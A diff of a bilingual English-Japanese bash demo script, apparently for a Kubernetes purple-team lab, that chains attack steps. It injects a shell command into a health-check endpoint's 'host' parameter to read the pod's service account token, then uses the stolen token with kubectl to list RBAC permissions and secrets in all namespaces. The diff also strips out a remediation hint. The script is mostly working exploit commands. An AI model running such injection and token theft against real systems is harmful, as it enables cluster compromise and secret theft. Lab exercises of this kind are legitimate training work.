@@ -17,9 +17,7 @@ echo "=================================================================="
 echo -e "\n[Phase 1-2] Exploiting /api/v1/health RCE & Extracting K8s JWT Token..."
 echo "[フェーズ 1-2] /api/v1/health のRCEを悪用し、K8s JWTトークンを窃取中..."
 SA_TOKEN=$(curl -sG "http://$TARGET_IP:$API_PORT/api/v1/health" \
-  --data-urlencode "host=127.0.0.1; cat /var/run/secrets/kubernetes.io/serviceaccount/token" \
-
-  | jq -r .diagnostic_output | tail -n 1)
+  --data-urlencode "host=127.0.0.1; cat /var/run/secrets/kubernetes.io/serviceaccount/token" | jq -r .diagnostic_output | tail -n 1)
 
 if [[ -z "$SA_TOKEN" || "$SA_TOKEN" == "null" ]]; then
   echo "❌ Failed to retrieve ServiceAccount token. Ensure target node is online."
@@ -31,15 +29,12 @@ echo "✅ Captured JWT Token: ${SA_TOKEN:0:45}..."
 echo -e "\n[Phase 3] Enumerating Kubernetes RBAC Permissions (Port $K3S_PORT)..."
 echo "[フェーズ 3] Kubernetes RBAC権限の列挙を実行中..."
 kubectl --server="https://$TARGET_IP:$K3S_PORT" --insecure-skip-tls-verify \
-  --token="$SA_TOKEN" auth can-i --list | head -n 15
+  --token="$SA_TOKEN" auth can-i --list
 
-echo -e "\n[Phase 3] Listing Cluster Secrets Across All Namespaces..."
-echo "[フェーズ 3] 全名前空間のクラスターシークレットを一覧取得中..."
+echo -e "\n[Phase 3] Attempting Secret Enumeration (Blocked if Phase 4 Hardening is Active)..."
+echo "[フェーズ 3] シークレット列挙を試行中（フェーズ4堅牢化済みならブロックされます）..."
 kubectl --server="https://$TARGET_IP:$K3S_PORT" --insecure-skip-tls-verify \
   --token="$SA_TOKEN" get secrets -A
 
-# Phase 4: Purple Team Validation Check
-echo -e "\n[Phase 4] Purple Team Remediation Status:"
-echo "[フェーズ 4] パープルチーム堅牢化ステータス:"
-echo "👉 Apply 04-aramaki-hardening/serano-hardened-rbac.yaml & delete laughingman-debug-binding on target node to revoke cluster-wide access."
+echo -e "\n✅ Demo Execution Complete! / デモ実行完了！"
 echo "=================================================================="
